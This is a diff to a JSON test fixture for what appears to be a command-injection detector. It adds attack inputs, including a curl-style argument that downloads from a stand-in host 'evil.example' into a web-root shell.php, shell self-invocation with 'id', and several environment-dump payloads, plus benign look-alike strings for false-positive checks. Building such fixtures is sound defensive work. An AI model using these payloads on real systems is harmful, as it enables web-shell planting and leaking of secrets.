@@ -505,6 +505,46 @@
    [
     "q",
     "--upload-pack=touch /tmp/x"
+   ],
+   [
+    "q",
+    "--output=/var/www/html/x.php"
+   ],
+   [
+    "q",
+    "-o /var/www/html/shell.php http://evil.example/x"
+   ]
+  ],
+  "cmdi.self_shell": [
+   [
+    "q",
+    ";$0 -c id"
+   ],
+   [
+    "q",
+    "|$0 -c 'id'"
+   ]
+  ],
+  "cmdi.env_dump": [
+   [
+    "q",
+    ";env"
+   ],
+   [
+    "q",
+    "|env"
+   ],
+   [
+    "q",
+    "&&env;"
+   ],
+   [
+    "q",
+    "&env"
+   ],
+   [
+    "q",
+    "x;/usr/bin/env #"
    ]
   ]
  },
@@ -747,6 +787,42 @@
   [
    "q",
    "Dog & cat #2 winner"
+  ],
+  [
+   "q",
+   "dev & env vars"
+  ],
+  [
+   "q",
+   "costs $0 -cheap!"
+  ],
+  [
+   "q",
+   "env variables guide"
+  ],
+  [
+   "q",
+   "output = report.pdf"
+  ],
+  [
+   "q",
+   "Staging & env"
+  ],
+  [
+   "q",
+   "prod & env"
+  ],
+  [
+   "q",
+   "Set & match"
+  ],
+  [
+   "q",
+   "Meeting moved; set"
+  ],
+  [
+   "q",
+   "Fix it; set"
   ]
  ]
 }
